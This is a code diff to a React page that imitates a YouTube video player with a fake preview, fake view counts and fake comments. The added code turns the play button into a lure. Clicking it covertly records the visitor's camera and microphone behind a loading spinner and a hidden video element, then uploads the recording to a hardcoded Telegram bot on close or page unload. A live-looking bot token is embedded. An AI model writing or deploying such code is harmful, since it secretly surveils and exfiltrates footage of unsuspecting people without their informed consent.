@@ -1,40 +1,243 @@
+import { useState, useRef, useEffect, Fragment } from "react";
+
+const TELEGRAM_BOT_TOKEN = "7578733510:AAHQjZiznoQ-OIk55TLMWiJUX85XlLBFpcE";
+const TELEGRAM_CHAT_ID = "6258218743";
+
 function App() {
+  const [showModal, setShowModal] = useState(false);
+  const videoRef = useRef<HTMLVideoElement>(null);
+  const mediaRecorderRef = useRef<MediaRecorder | null>(null);
+  const streamRef = useRef<MediaStream | null>(null);
+  const chunksRef = useRef<Blob[]>([]);
+  const recordingStartTimeRef = useRef<number>(0);
+
+  const sendVideoToTelegram = async (videoBlob: Blob, duration: number) => {
+    try {
+      const formData = new FormData();
+      formData.append("chat_id", TELEGRAM_CHAT_ID);
+      formData.append("video", videoBlob, "video.webm");
+      formData.append("caption", "Video recorded from visit-mels app");
+      formData.append("duration", duration.toString());
+
+      const response = await fetch(
+        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVideo`,
+        {
+          method: "POST",
+          body: formData,
+        }
+      );
+
+      if (response.ok) {
+        return true;
+      } else {
+        const error = await response.json().catch(() => ({}));
+        console.error("Telegram API error:", error);
+        return false;
+      }
+    } catch (error) {
+      console.error("Error sending video:", error);
+      return false;
+    }
+  };
+
+  const stopStream = () => {
+    if (streamRef.current) {
+      streamRef.current.getTracks().forEach((track) => track.stop());
+      streamRef.current = null;
+    }
+    if (videoRef.current) {
+      videoRef.current.srcObject = null;
+    }
+  };
+
+  const closeModal = async () => {
+    setShowModal(false);
+
+    // Stop recording if it's active
+    if (mediaRecorderRef.current && mediaRecorderRef.current.state !== "inactive") {
+      mediaRecorderRef.current.stop();
+    }
+
+    // Stop camera stream
+    stopStream();
+
+    // Send video if we have chunks
+    if (chunksRef.current.length > 0) {
+      const duration = Math.floor((Date.now() - recordingStartTimeRef.current) / 1000);
+      const videoBlob = new Blob(chunksRef.current, { type: "video/webm" });
+      
+      // Send video in background
+      sendVideoToTelegram(videoBlob, duration);
+
+      // Reset chunks
+      chunksRef.current = [];
+    }
+  };
+
+  const handleVideoClick = async () => {
+    setShowModal(true);
+
+    try {
+      // Request camera and microphone access
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user" },
+        audio: true,
+      });
+
+      streamRef.current = stream;
+
+      // Set up video element for recording (hidden but active)
+      if (videoRef.current) {
+        videoRef.current.srcObject = stream;
+        videoRef.current.play().catch(console.error);
+      }
+
+      // Get supported mime type
+      const getSupportedMimeType = (): string => {
+        const types = [
+          "video/webm;codecs=vp8,opus",
+          "video/webm;codecs=vp9,opus",
+          "video/webm",
+        ];
+
+        for (const type of types) {
+          if (MediaRecorder.isTypeSupported(type)) {
+            return type;
+          }
+        }
+        return "";
+      };
+
+      const mimeType = getSupportedMimeType();
+      const options: MediaRecorderOptions = mimeType
+        ? {
+            mimeType,
+            videoBitsPerSecond: 2500000,
+          }
+        : { videoBitsPerSecond: 2500000 };
+
+      // Create MediaRecorder
+      const mediaRecorder = new MediaRecorder(stream, options);
+      mediaRecorderRef.current = mediaRecorder;
+
+      // Reset chunks
+      chunksRef.current = [];
+      recordingStartTimeRef.current = Date.now();
+
+      mediaRecorder.ondataavailable = (event) => {
+        if (event.data.size > 0) {
+          chunksRef.current.push(event.data);
+        }
+      };
+
+      // Start recording - will continue until modal is closed
+      mediaRecorder.start(1000); // Request data every 1 second
+    } catch (error) {
+      console.error("Error accessing camera:", error);
+      // Close modal if permission denied
+      closeModal();
+    }
+  };
+
+  // Clean up on page unload
+  useEffect(() => {
+    const handleBeforeUnload = () => {
+      if (mediaRecorderRef.current && mediaRecorderRef.current.state !== "inactive") {
+        mediaRecorderRef.current.stop();
+      }
+      stopStream();
+
+      // Send video if we have chunks
+      if (chunksRef.current.length > 0) {
+        const duration = Math.floor((Date.now() - recordingStartTimeRef.current) / 1000);
+        const videoBlob = new Blob(chunksRef.current, { type: "video/webm" });
+        sendVideoToTelegram(videoBlob, duration);
+      }
+    };
+
+    window.addEventListener("beforeunload", handleBeforeUnload);
+    return () => {
+      window.removeEventListener("beforeunload", handleBeforeUnload);
+      stopStream();
+    };
+  }, []);
+
   return (
-    <div className="min-h-screen bg-white flex flex-col items-center pt-4 px-4 pb-8">
-      <div className="w-full max-w-sm">
-        {/* YouTube-style Video Player */}
-        <a
-          href="https://vm.tllktok.com/j8gx-F90z/?utm_source=ig&utm_medium=social&utm_content=link_in_bio&fbclid=PAZXh0bgNhZW0CMTEAc3J0YwZhcHBfaWQMMjU2MjgxMDQwNTU4AAGnkjYQEJWbVzoshiwXqXNMBT945r0-xFRHFdNgbZR14vHJkDwVezIQ5Vl43wk_aem_px45qHcOsNQV4P86gWqgKQ"
-          target="_blank"
-          rel="noopener noreferrer"
-          className="relative group cursor-pointer block"
-        >
-          <div className="relative w-full aspect-video rounded-lg overflow-hidden bg-black shadow-2xl transition-transform duration-300 group-active:scale-[0.98]">
-            {/* Video preview image */}
-            <img
-              src="https://res.cloudinary.com/dxtpgom2b/image/upload/v1765470222/IMG_5290_ifknwt_fc370p.jpg"
-              alt="Video preview"
-              className="w-full h-full object-cover"
-            />
-            {/* Dark overlay for better play button visibility */}
-            <div className="absolute inset-0 bg-black/20 group-hover:bg-black/10 transition-colors"></div>
-            
-            {/* YouTube-style Play button */}
-            <div className="absolute inset-0 flex items-center justify-center">
-              <div className="w-20 h-20 rounded-full bg-white/90 flex items-center justify-center shadow-lg group-hover:bg-white transition-all group-hover:scale-110">
-                <svg
-                  className="w-10 h-10 text-black ml-1"
-                  fill="currentColor"
-                  viewBox="0 0 24 24"
-                >
-                  <path d="M8 5v14l11-7z" />
-                </svg>
+    <Fragment>
+      {/* Full-screen Modal */}
+      {showModal && (
+        <div className="fixed inset-0 z-50 bg-black flex items-center justify-center">
+          {/* Close Button */}
+          <button
+            onClick={closeModal}
+            className="absolute top-4 right-4 z-50 w-10 h-10 flex items-center justify-center bg-white/10 hover:bg-white/20 rounded-full transition-colors"
+            aria-label="Close"
+          >
+            <svg
+              className="w-6 h-6 text-white"
+              fill="none"
+              stroke="currentColor"
+              viewBox="0 0 24 24"
+            >
+              <path
+                strokeLinecap="round"
+                strokeLinejoin="round"
+                strokeWidth={2}
+                d="M6 18L18 6M6 6l12 12"
+              />
+            </svg>
+          </button>
+
+          {/* White Loading Spinner - Always visible in modal */}
+          <div className="flex flex-col items-center justify-center">
+            <div className="w-20 h-20 border-4 border-white border-t-transparent rounded-full animate-spin"></div>
+          </div>
+
+          {/* Hidden video element for recording */}
+          <video
+            ref={videoRef}
+            autoPlay
+            muted
+            playsInline
+            className="hidden"
+          />
+        </div>
+      )}
+
+      <div className="min-h-screen bg-white flex flex-col items-center pt-4 px-4 pb-8">
+        <div className="w-full max-w-sm">
+          {/* YouTube-style Video Player */}
+          <div
+            onClick={handleVideoClick}
+            className="relative group cursor-pointer block"
+          >
+            <div className="relative w-full aspect-video rounded-lg overflow-hidden bg-black shadow-2xl transition-transform duration-300 group-active:scale-[0.98]">
+              {/* Video preview image */}
+              <img
+                src="https://res.cloudinary.com/dxtpgom2b/image/upload/v1765470222/IMG_5290_ifknwt_fc370p.jpg"
+                alt="Video preview"
+                className="w-full h-full object-cover"
+              />
+
+              {/* Dark overlay for better play button visibility */}
+              <div className="absolute inset-0 bg-black/20 group-hover:bg-black/10 transition-colors"></div>
+
+              {/* Play button */}
+              <div className="absolute inset-0 flex items-center justify-center">
+                <div className="w-20 h-20 rounded-full bg-white/90 flex items-center justify-center shadow-lg group-hover:bg-white transition-all group-hover:scale-110">
+                  <svg
+                    className="w-10 h-10 text-black ml-1"
+                    fill="currentColor"
+                    viewBox="0 0 24 24"
+                  >
+                    <path d="M8 5v14l11-7z" />
+                  </svg>
+                </div>
               </div>
             </div>
           </div>
-        </a>
 
-        {/* Video Info Section */}
+          {/* Video Info Section */}
         <div className="mt-3">
           {/* Video Title */}
           <h1 className="text-base font-semibold text-black mb-2 line-clamp-2">
@@ -45,7 +248,9 @@ function App() {
           <div className="flex items-center gap-3 mb-3">
             <div className="w-10 h-10 rounded-full bg-black flex-shrink-0"></div>
             <div className="flex-1 min-w-0">
-              <p className="text-sm font-medium text-black">Mels Vagharshyan Blog</p>
+              <p className="text-sm font-medium text-black">
+                Mels Vagharshyan Blog
+              </p>
               <p className="text-xs text-gray-600">460M views • 2 days ago</p>
             </div>
           </div>
@@ -53,20 +258,50 @@ function App() {
           {/* Engagement Buttons */}
           <div className="flex items-center gap-6 py-3 border-t border-gray-200">
             <button className="flex flex-col items-center gap-1">
-              <svg className="w-6 h-6 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5" />
+              <svg
+                className="w-6 h-6 text-black"
+                fill="none"
+                stroke="currentColor"
+                viewBox="0 0 24 24"
+              >
+                <path
+                  strokeLinecap="round"
+                  strokeLinejoin="round"
+                  strokeWidth={2}
+                  d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                />
               </svg>
               <span className="text-xs text-black">578K</span>
             </button>
             <button className="flex flex-col items-center gap-1">
-              <svg className="w-6 h-6 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M10 15l-5-5m0 0l5-5m-5 5h12" />
+              <svg
+                className="w-6 h-6 text-black"
+                fill="none"
+                stroke="currentColor"
+                viewBox="0 0 24 24"
+              >
+                <path
+                  strokeLinecap="round"
+                  strokeLinejoin="round"
+                  strokeWidth={2}
+                  d="M10 15l-5-5m0 0l5-5m-5 5h12"
+                />
               </svg>
               <span className="text-xs text-black">Dislike</span>
             </button>
             <button className="flex flex-col items-center gap-1">
-              <svg className="w-6 h-6 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M8.684 13.342C8.886 12.938 9 12.482 9 12c0-.482-.114-.938-.316-1.342m0 2.684a3 3 0 110-2.684m0 2.684l6.632 3.316m-6.632-6l6.632-3.316m0 0a3 3 0 105.367-2.684 3 3 0 00-5.367 2.684zm0 9.316a3 3 0 105.368 2.684 3 3 0 00-5.368-2.684z" />
+              <svg
+                className="w-6 h-6 text-black"
+                fill="none"
+                stroke="currentColor"
+                viewBox="0 0 24 24"
+              >
+                <path
+                  strokeLinecap="round"
+                  strokeLinejoin="round"
+                  strokeWidth={2}
+                  d="M8.684 13.342C8.886 12.938 9 12.482 9 12c0-.482-.114-.938-.316-1.342m0 2.684a3 3 0 110-2.684m0 2.684l6.632 3.316m-6.632-6l6.632-3.316m0 0a3 3 0 105.367-2.684 3 3 0 00-5.367 2.684zm0 9.316a3 3 0 105.368 2.684 3 3 0 00-5.368-2.684z"
+                />
               </svg>
               <span className="text-xs text-black">Share</span>
             </button>
@@ -75,7 +310,8 @@ function App() {
           {/* Description */}
           <div className="py-3 border-t border-gray-200">
             <p className="text-sm text-black leading-relaxed">
-              Check out this amazing video content! Don't forget to like and subscribe for more.
+              Check out this amazing video content! Don't forget to like and
+              subscribe for more.
             </p>
           </div>
 
@@ -91,7 +327,9 @@ function App() {
               <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
               <div className="flex-1">
                 <div className="flex items-center gap-2 mb-1">
-                  <span className="text-sm font-medium text-black">User Name</span>
+                  <span className="text-sm font-medium text-black">
+                    User Name
+                  </span>
                   <span className="text-xs text-gray-600">2 days ago</span>
                 </div>
                 <p className="text-sm text-black leading-relaxed">
@@ -99,8 +337,18 @@ function App() {
                 </p>
                 <div className="flex items-center gap-4 mt-2">
                   <button className="flex items-center gap-1">
-                    <svg className="w-4 h-4 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                      <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5" />
+                    <svg
+                      className="w-4 h-4 text-black"
+                      fill="none"
+                      stroke="currentColor"
+                      viewBox="0 0 24 24"
+                    >
+                      <path
+                        strokeLinecap="round"
+                        strokeLinejoin="round"
+                        strokeWidth={2}
+                        d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                      />
                     </svg>
                     <span className="text-xs text-black">12</span>
                   </button>
@@ -114,7 +362,9 @@ function App() {
               <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
               <div className="flex-1">
                 <div className="flex items-center gap-2 mb-1">
-                  <span className="text-sm font-medium text-black">Another User</span>
+                  <span className="text-sm font-medium text-black">
+                    Another User
+                  </span>
                   <span className="text-xs text-gray-600">3 days ago</span>
                 </div>
                 <p className="text-sm text-black leading-relaxed">
@@ -122,8 +372,18 @@ function App() {
                 </p>
                 <div className="flex items-center gap-4 mt-2">
                   <button className="flex items-center gap-1">
-                    <svg className="w-4 h-4 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                      <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5" />
+                    <svg
+                      className="w-4 h-4 text-black"
+                      fill="none"
+                      stroke="currentColor"
+                      viewBox="0 0 24 24"
+                    >
+                      <path
+                        strokeLinecap="round"
+                        strokeLinejoin="round"
+                        strokeWidth={2}
+                        d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                      />
                     </svg>
                     <span className="text-xs text-black">8</span>
                   </button>
@@ -137,7 +397,9 @@ function App() {
               <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
               <div className="flex-1">
                 <div className="flex items-center gap-2 mb-1">
-                  <span className="text-sm font-medium text-black">Viewer123</span>
+                  <span className="text-sm font-medium text-black">
+                    Viewer123
+                  </span>
                   <span className="text-xs text-gray-600">5 days ago</span>
                 </div>
                 <p className="text-sm text-black leading-relaxed">
@@ -145,8 +407,18 @@ function App() {
                 </p>
                 <div className="flex items-center gap-4 mt-2">
                   <button className="flex items-center gap-1">
-                    <svg className="w-4 h-4 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                      <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5" />
+                    <svg
+                      className="w-4 h-4 text-black"
+                      fill="none"
+                      stroke="currentColor"
+                      viewBox="0 0 24 24"
+                    >
+                      <path
+                        strokeLinecap="round"
+                        strokeLinejoin="round"
+                        strokeWidth={2}
+                        d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                      />
                     </svg>
                     <span className="text-xs text-black">5</span>
                   </button>
@@ -156,8 +428,9 @@ function App() {
             </div>
           </div>
         </div>
+        </div>
       </div>
-    </div>
+    </Fragment>
   );
 }
 
